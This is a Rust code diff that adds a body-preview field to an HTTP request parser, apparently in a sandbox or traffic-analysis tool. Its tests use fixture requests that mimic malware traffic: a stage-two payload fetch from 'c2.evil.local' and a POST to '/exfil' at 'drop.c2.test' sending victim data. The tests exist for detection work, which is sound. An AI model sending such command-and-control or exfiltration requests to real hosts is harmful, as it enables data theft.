@@ -153,6 +153,7 @@ pub struct HttpRequestInfo {
     pub path: String,
     pub host: Option<String>,
     pub user_agent: Option<String>,
+    pub body_preview: Option<String>,
 }
 
 fn is_tls_grease(val: u16) -> bool {
@@ -287,14 +288,13 @@ fn clean_http_field(raw: &str, max_chars: usize) -> String {
         .to_string()
 }
 
-/// Parse an HTTP/1.x request head cleanly (method, path, Host, User-Agent).
+/// Parse an HTTP/1.x request head cleanly (method, path, Host, User-Agent, and optional body preview).
 pub fn parse_http_request(buf: &[u8]) -> Option<HttpRequestInfo> {
     const METHODS: &[&str] = &[
         "GET", "POST", "PUT", "HEAD", "DELETE", "OPTIONS", "PATCH", "CONNECT",
     ];
-    let head_end = buf
-        .windows(4)
-        .position(|w| w == b"\r\n\r\n")
+    let sep_pos = buf.windows(4).position(|w| w == b"\r\n\r\n");
+    let head_end = sep_pos
         .map(|pos| pos + 4)
         .unwrap_or_else(|| buf.len().min(4096));
     let head_text = std::str::from_utf8(&buf[..head_end]).ok()?;
@@ -329,11 +329,22 @@ pub fn parse_http_request(buf: &[u8]) -> Option<HttpRequestInfo> {
         }
     }
 
+    let body_preview = sep_pos.and_then(|pos| {
+        let body = &buf[pos + 4..];
+        if body.is_empty() {
+            return None;
+        }
+        let lossy = String::from_utf8_lossy(&body[..body.len().min(256)]);
+        let cleaned = clean_http_field(&lossy, 160);
+        (!cleaned.is_empty()).then_some(cleaned)
+    });
+
     Some(HttpRequestInfo {
         method: method.to_string(),
         path: clean_http_field(raw_path, 256),
         host,
         user_agent,
+        body_preview,
     })
 }
 
@@ -405,7 +416,17 @@ mod tests {
         assert_eq!(info.path, "/stage2.bin");
         assert_eq!(info.host.as_deref(), Some("c2.evil.local:8443"));
         assert_eq!(info.user_agent.as_deref(), Some("KineDexTest/1.0"));
+        assert!(info.body_preview.is_none());
         assert!(parse_http_request(b"\x16\x03\x01binary").is_none());
+
+        let post =
+            b"POST /exfil HTTP/1.1\r\nHost: drop.c2.test\r\n\r\nuser=victim&host=WIN11-SANDBOX";
+        let post_info = parse_http_request(post).expect("valid POST request");
+        assert_eq!(post_info.method, "POST");
+        assert_eq!(
+            post_info.body_preview.as_deref(),
+            Some("user=victim&host=WIN11-SANDBOX")
+        );
     }
 
     #[test]
